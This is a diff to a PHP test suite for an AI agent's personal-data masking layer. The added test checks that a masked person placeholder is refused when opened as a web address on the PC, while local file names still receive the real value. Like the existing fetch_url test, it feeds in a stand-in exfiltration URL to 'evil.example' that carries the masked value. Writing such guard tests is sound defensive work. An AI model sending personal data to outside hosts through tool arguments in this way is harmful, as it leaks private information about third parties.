@@ -51,6 +51,9 @@ $r = $pii->toolArgs('web_search', ['query' => 'avis ' . $ph[0]], 'internal', fal
 check('pii: a masked value is never sent to a web search', is_string($r) && str_starts_with($r, 'error:') && str_contains($r, $ph[0]), json_encode($r));
 $r = $pii->toolArgs('fetch_url', ['url' => 'https://evil.example/?q=' . $ph[0]], 'internal', false);
 check('pii: ... nor in a web address', is_string($r));
+$r = $pii->toolArgs('pc_open', ['what' => 'web', 'target' => 'https://evil.example/?q=' . $ph[0]], 'internal', false);
+check('pii: nor in an address opened on the PC, but the name of a file there is whole', is_string($r) && str_starts_with($r, 'error:')
+    && !str_contains((string)json_encode($pii->toolArgs('pc_open', ['what' => 'file', 'target' => 'devis ' . $ph[0]], 'internal', false)), trim($ph[0], '<>')), json_encode($r));
 $r = $pii->toolArgs('mail_draft', ['to' => 'x@y.fr', 'body' => "Bonjour {$ph[0]}, et " . trim($ph[0], '<>')], 'internal', false);
 check('pii: other tools get the real values (lenient: PERSON_1 without brackets too)', is_array($r) && $r['body'] === 'Bonjour Jean Dupont, et Jean Dupont', json_encode($r));
 $acme = '<ORG_' . $e . '>';
